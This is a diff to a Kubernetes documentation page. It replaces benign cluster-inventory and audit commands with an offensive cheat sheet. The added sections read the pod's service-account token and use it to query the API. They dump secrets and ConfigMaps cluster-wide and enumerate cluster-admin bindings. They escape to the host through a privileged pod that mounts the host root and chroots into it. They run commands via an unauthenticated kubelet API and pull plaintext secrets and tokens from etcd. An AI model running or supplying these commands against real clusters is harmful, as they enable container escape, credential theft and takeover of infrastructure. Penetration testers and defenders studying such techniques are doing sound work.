@@ -39,59 +39,29 @@ Replace `demo`, `app-pod` and other resource names with your workload. Kubernete
 
 <details open>
 
-<summary>Context & Inventory</summary>
+<summary>Pod Enumeration from Inside</summary>
 
-{% code title="Identify the selected cluster" overflow="wrap" %}
-```bash
-kubectl config current-context
+{% code title="Service account JWT token — auto-mounted in pods" overflow="wrap" %}
+```text
+cat /var/run/secrets/kubernetes.io/serviceaccount/token
 ```
 {% endcode %}
 
-{% code title="Inspect contexts without exposing credential material" overflow="wrap" %}
-```bash
-kubectl config get-contexts
+{% code title="Current namespace" overflow="wrap" %}
+```text
+cat /var/run/secrets/kubernetes.io/serviceaccount/namespace
 ```
 {% endcode %}
 
-{% code title="List workload placement and addresses" overflow="wrap" %}
-```bash
-kubectl get pods --all-namespaces -o wide
+{% code title="K8s API server address from environment variables" overflow="wrap" %}
+```text
+env | grep KUBERNETES
 ```
 {% endcode %}
 
-{% code title="Discover API resources available on this server" overflow="wrap" %}
-```bash
-kubectl api-resources
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>RBAC & Service Accounts</summary>
-
-{% code title="List actions allowed for the current namespace" overflow="wrap" %}
-```bash
-kubectl auth can-i --list -n demo
-```
-{% endcode %}
-
-{% code title="Check whether secrets can be listed" overflow="wrap" %}
-```bash
-kubectl auth can-i list secrets -n demo
-```
-{% endcode %}
-
-{% code title="Inspect role bindings for privilege relationships" overflow="wrap" %}
-```bash
-kubectl get rolebindings,clusterrolebindings --all-namespaces -o yaml
-```
-{% endcode %}
-
-{% code title="Inspect a workload identity" overflow="wrap" %}
-```bash
-kubectl get serviceaccount workload-sa -n demo -o yaml
+{% code title="List namespaces with SA token" overflow="wrap" %}
+```text
+curl -sSk -H "Authorization: Bearer $(cat /var/run/secrets/kubernetes.io/serviceaccount/token)" https://kubernetes.default.svc/api/v1/namespaces
 ```
 {% endcode %}
 
@@ -99,29 +69,23 @@ kubectl get serviceaccount workload-sa -n demo -o yaml
 
 <details open>
 
-<summary>Pod & Network Configuration</summary>
+<summary>Secrets Access</summary>
 
-{% code title="Review security context, mounts and service account" overflow="wrap" %}
-```bash
-kubectl get pod app-pod -n demo -o yaml
+{% code title="List secrets in default namespace" overflow="wrap" %}
+```text
+curl -sSk -H "Authorization: Bearer $TOKEN" https://kubernetes.default.svc/api/v1/namespaces/default/secrets
 ```
 {% endcode %}
 
-{% code title="Check namespace Pod Security labels" overflow="wrap" %}
-```bash
-kubectl get namespace demo --show-labels
+{% code title="All cluster secrets (if kubectl available)" overflow="wrap" %}
+```text
+kubectl get secrets --all-namespaces -o yaml
 ```
 {% endcode %}
 
-{% code title="Inspect traffic isolation rules" overflow="wrap" %}
-```bash
-kubectl get networkpolicy -n demo -o yaml
-```
-{% endcode %}
-
-{% code title="Review the application service account token mount" overflow="wrap" %}
-```bash
-kubectl exec -n demo app-pod -- ls -l /var/run/secrets/kubernetes.io/serviceaccount
+{% code title="ConfigMaps may contain credentials" overflow="wrap" %}
+```text
+kubectl get configmaps --all-namespaces -o yaml
 ```
 {% endcode %}
 
@@ -129,29 +93,71 @@ kubectl exec -n demo app-pod -- ls -l /var/run/secrets/kubernetes.io/serviceacco
 
 <details open>
 
-<summary>Diagnostics & Exposure</summary>
+<summary>RBAC Enumeration</summary>
 
-{% code title="Inspect pod events and container errors" overflow="wrap" %}
-```bash
-kubectl describe pod app-pod -n demo
+{% code title="What actions can the current service account perform?" overflow="wrap" %}
+```text
+kubectl auth can-i --list
 ```
 {% endcode %}
 
-{% code title="Read recent application logs" overflow="wrap" %}
-```bash
-kubectl logs -n demo app-pod --tail=100
+{% code title="Find who has cluster-admin binding" overflow="wrap" %}
+```text
+kubectl get clusterrolebindings -o yaml | grep -A5 "subjects"
 ```
 {% endcode %}
 
-{% code title="Forward a local port to an application service" overflow="wrap" %}
-```bash
-kubectl port-forward -n demo service/app 8080:80
+</details>
+
+<details open>
+
+<summary>Privileged Pod Escape</summary>
+
+{% code title="Create privileged pod with host filesystem mount — chroot into host" overflow="wrap" %}
+```text
+kubectl run escape --image=ubuntu --restart=Never --privileged --overrides='{"spec":{"containers":[{"name":"escape","image":"ubuntu","command":["bash","-c","chroot /host bash"],"volumeMounts":[{"mountPath":"/host","name":"host"}],"securityContext":{"privileged":true}}],"volumes":[{"name":"host","hostPath":{"path":"/"}}]}}'
 ```
 {% endcode %}
 
-{% code title="List ingress hosts and backend routing" overflow="wrap" %}
-```bash
-kubectl get ingress --all-namespaces -o wide
+</details>
+
+<details open>
+
+<summary>Kubelet API (often unauthenticated)</summary>
+
+{% code title="List all pods on node via unauthenticated kubelet API" overflow="wrap" %}
+```text
+curl -sk https://<NODE_IP>:10250/pods
+```
+{% endcode %}
+
+{% code title="Execute command in any pod on the node via kubelet API" overflow="wrap" %}
+```text
+curl -sk -X POST https://<NODE_IP>:10250/run/<ns>/<pod>/<container> -d "cmd=id"
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>etcd (stores all secrets unencrypted)</summary>
+
+{% code title="List all keys stored in etcd" overflow="wrap" %}
+```text
+ETCDCTL_API=3 etcdctl get / --prefix --keys-only
+```
+{% endcode %}
+
+{% code title="Get specific secret from etcd — plaintext" overflow="wrap" %}
+```text
+ETCDCTL_API=3 etcdctl get /registry/secrets/default/mysecret
+```
+{% endcode %}
+
+{% code title="Find all tokens stored in etcd" overflow="wrap" %}
+```text
+ETCDCTL_API=3 etcdctl get / --prefix | grep -A1 "token"
 ```
 {% endcode %}
 
